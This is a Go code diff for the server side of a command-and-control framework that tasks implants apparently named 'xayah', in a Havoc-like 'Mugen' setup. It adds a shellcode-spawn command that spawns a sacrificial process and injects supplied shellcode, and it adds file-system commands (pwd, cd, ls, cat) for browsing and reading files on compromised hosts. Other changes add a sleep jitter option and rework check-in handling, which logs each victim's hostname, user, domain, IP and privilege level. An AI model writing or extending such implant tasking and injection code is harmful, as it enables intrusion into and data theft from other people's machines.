@@ -84,18 +84,20 @@ func xayahCommands() []mugen.AgentCommand {
 			NeedAdmin:   false,
 			Params: []mugen.AgentCommandParam{
 				{Name: "ms", IsFilePath: false, IsOptional: false},
+				{Name: "jitter", IsFilePath: false, IsOptional: true},
 			},
+			Help: "Usage: sleep <ms>  (not Demon sleep/jitter — ms only, min 100)",
 			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
 				msStr, ok := args["ms"].(string)
-				if !ok {
-					return nil, fmt.Errorf("sleep: missing ms parameter")
+				if !ok || strings.TrimSpace(msStr) == "" {
+					return nil, fmt.Errorf("sleep: missing ms (example: sleep 5000)")
 				}
 				var ms uint32
-				if _, err := fmt.Sscan(msStr, &ms); err != nil {
-					return nil, fmt.Errorf("sleep: invalid ms value: %w", err)
+				if _, err := fmt.Sscanf(strings.Fields(msStr)[0], "%d", &ms); err != nil {
+					return nil, fmt.Errorf("sleep: invalid ms %q (example: sleep 5000)", msStr)
 				}
 				if ms < 100 || ms > 3_600_000 {
-					return nil, fmt.Errorf("sleep: ms out of range [100, 3600000]")
+					return nil, fmt.Errorf("sleep: ms must be 100–3600000 (got %d); not Demon-style sleep 0 0", ms)
 				}
 				return protocol.BuildSleep(ms), nil
 			},
@@ -273,6 +275,108 @@ func xayahCommands() []mugen.AgentCommand {
 			},
 		},
 		{
+			CommandId:   int(protocol.CmdShellcodeSpawn),
+			Name:        "shellcode-spawn",
+			Description: "Spawn a sacrificial process and inject shellcode (loaded spawn technique or builtin)",
+			NeedAdmin:   false,
+			Params: []mugen.AgentCommandParam{
+				{Name: "Arch", IsFilePath: false, IsOptional: false},
+				{Name: "SpawnTo", IsFilePath: false, IsOptional: true},
+				{Name: "Shellcode Path", IsFilePath: true, IsOptional: false},
+				{Name: "Argument", IsFilePath: false, IsOptional: true},
+			},
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				archStr, _ := args["Arch"].(string)
+				spawnTo, _ := args["SpawnTo"].(string)
+				var arch uint32
+				switch strings.ToLower(strings.TrimSpace(archStr)) {
+				case "x64", "amd64", "64":
+					arch = protocol.ScArchX64
+				case "x86", "i386", "32":
+					arch = protocol.ScArchX86
+				default:
+					return nil, fmt.Errorf("shellcode-spawn: Arch must be x64 or x86")
+				}
+				sc, src, err := resolveBinaryFile(args, "Shellcode Path")
+				if err != nil {
+					return nil, fmt.Errorf("shellcode-spawn: %w", err)
+				}
+				if len(sc) == 0 {
+					return nil, fmt.Errorf("shellcode-spawn: empty shellcode")
+				}
+				if len(sc) > protocol.MaxMsgSize {
+					return nil, fmt.Errorf("shellcode-spawn: shellcode too large (%d bytes)", len(sc))
+				}
+				var argv []byte
+				if a, ok := args["Argument"].(string); ok && a != "" {
+					if dec, err := base64.StdEncoding.DecodeString(a); err == nil {
+						argv = dec
+					} else {
+						argv = []byte(a)
+					}
+				}
+				if id, ok := args["DemonID"].(string); ok {
+					logger.Info("[%s] shellcode-spawn: arch=%s spawnTo=%q %d bytes (%s)",
+						id, archStr, spawnTo, len(sc), src)
+				}
+				return protocol.BuildShellcodeSpawn(arch, strings.TrimSpace(spawnTo), sc, 0, argv, 0), nil
+			},
+		},
+		{
+			CommandId:   int(protocol.CmdPwd),
+			Name:        "pwd",
+			Description: "Print current working directory",
+			NeedAdmin:   false,
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				return protocol.BuildPwd(), nil
+			},
+		},
+		{
+			CommandId:   int(protocol.CmdCd),
+			Name:        "cd",
+			Description: "Change working directory",
+			NeedAdmin:   false,
+			Params: []mugen.AgentCommandParam{
+				{Name: "path", IsFilePath: false, IsOptional: false},
+			},
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				path, _ := args["path"].(string)
+				if strings.TrimSpace(path) == "" {
+					return nil, fmt.Errorf("cd: missing path")
+				}
+				return protocol.BuildCd(path), nil
+			},
+		},
+		{
+			CommandId:   int(protocol.CmdLs),
+			Name:        "ls",
+			Description: "List directory entries",
+			NeedAdmin:   false,
+			Params: []mugen.AgentCommandParam{
+				{Name: "path", IsFilePath: false, IsOptional: true},
+			},
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				path, _ := args["path"].(string)
+				return protocol.BuildLs(strings.TrimSpace(path)), nil
+			},
+		},
+		{
+			CommandId:   int(protocol.CmdCat),
+			Name:        "cat",
+			Description: "Read a file (max 512 KiB)",
+			NeedAdmin:   false,
+			Params: []mugen.AgentCommandParam{
+				{Name: "path", IsFilePath: false, IsOptional: false},
+			},
+			JobGenerate: func(agent *mugen.AgentDef, args map[string]any) ([]byte, error) {
+				path, _ := args["path"].(string)
+				if strings.TrimSpace(path) == "" {
+					return nil, fmt.Errorf("cat: missing path")
+				}
+				return protocol.BuildCat(strings.TrimSpace(path)), nil
+			},
+		},
+		{
 			CommandId:   int(protocol.CmdExit),
 			Name:        "exit",
 			Description: "Cleanly terminate the agent",
@@ -359,29 +463,32 @@ func xayahResponse(svc *mugen.Client, body map[string]any) []byte {
 
 	logger.Debug("xayahResponse: cmdID=0x%x agentPresent=%v", cmdID, agentInfo != nil)
 
+	if agentInfo == nil && cmdID != protocol.CmdCheckin {
+		logger.Error("xayahResponse: unregistered agent, cmd 0x%x rejected", cmdID)
+		return nil
+	}
+
 	// ================================================================ //
-	// Agent not yet registered -> only CHECKIN accepted                 //
+	// Agent registered (or check-in in progress)                          //
 	// ================================================================ //
-	if agentInfo == nil {
-		if cmdID != protocol.CmdCheckin {
-			logger.Error("xayahResponse: unregistered agent, cmd 0x%x rejected", cmdID)
-			return nil
-		}
+
+	switch cmdID {
+
+	case protocol.CmdCheckin:
 		info, err := protocol.ParseCheckin(p)
 		if err != nil {
 			logger.Error("xayahResponse: parseCheckin: %v", err)
 			return nil
 		}
-		logger.Info("[NEW AGENT] id=0x%08x host=%s user=%s domain=%s ip=%s proc=%s pid=%d arch=%s elevated=%v os=%s",
-			info.AgentID, info.Hostname, info.Username, info.Domain,
-			info.IPAddr, info.ProcessName(), info.PID,
-			info.ProcessArch(), info.IsElevated(), info.OSVersion())
+		if agentInfo == nil {
+			logger.Info("[NEW AGENT] id=0x%08x host=%s user=%s domain=%s ip=%s proc=%s pid=%d arch=%s elevated=%v os=%s",
+				info.AgentID, info.Hostname, info.Username, info.Domain,
+				info.IPAddr, info.ProcessName(), info.PID,
+				info.ProcessArch(), info.IsElevated(), info.OSVersion())
+		} else {
+			logger.Info("[%s] check-in -> notify Mugen UI (refresh session)", fmt.Sprintf("%08x", info.AgentID))
+		}
 
-		/*
-		 * Mugen expects "OS Version" as "major.minor.isServer.sp.build"
-		 * (5 dot-separated integers) and "OS Build" as a separate string.
-		 * See RegisterInfoToInstance -> getWindowsVersionString in agent.go.
-		 */
 		osVersionDot := fmt.Sprintf("%d.%d.%d.%d.%d",
 			info.OSMajor, info.OSMinor, 0, 0, info.OSBuild)
 
@@ -405,39 +512,9 @@ func xayahResponse(svc *mugen.Client, body map[string]any) []byte {
 			return nil
 		}
 
-		// Response: AgentID in little-endian 4 bytes
 		resp := make([]byte, 4)
 		binary.LittleEndian.PutUint32(resp, info.AgentID)
 		return resp
-	}
-
-	// ================================================================ //
-	// Agent registered                                                  //
-	// ================================================================ //
-
-	switch cmdID {
-
-	case protocol.CmdCheckin:
-		info, err := protocol.ParseCheckin(p)
-		if err != nil {
-			logger.Error("[%s] re-checkin: %s", agentIDStr, err)
-			return nil
-		}
-		out := fmt.Sprintf(
-			"\nMeta Data:\n"+
-				"  Agent ID    : %08x\n"+
-				"  Hostname    : %s\n"+
-				"  Username    : %s\n"+
-				"  Domain      : %s\n"+
-				"  IP          : %s\n"+
-				"  Process     : %s (PID %d)\n"+
-				"  Arch        : %s  Elevated : %v\n"+
-				"  OS          : %s\n",
-			info.AgentID, info.Hostname, info.Username, info.Domain,
-			info.IPAddr, info.ProcessName(), info.PID,
-			info.ProcessArch(), info.IsElevated(), info.OSVersion(),
-		)
-		_ = svc.ConsoleWrite(agentIDStr, mugen.MsgInfo, "checkin info:", out)
 
 	case protocol.CmdOutput:
 		out, err := protocol.ParseOutput(p)
@@ -461,7 +538,6 @@ func xayahResponse(svc *mugen.Client, body map[string]any) []byte {
 			return protocol.BuildNop()
 		}
 		if len(tasks) == 0 {
-			logger.Debug("[%s] empty queue -> NOP", agentIDStr)
 			return protocol.BuildNop()
 		}
 		logger.Info("[%s] sending tasks (%d bytes)", agentIDStr, len(tasks))
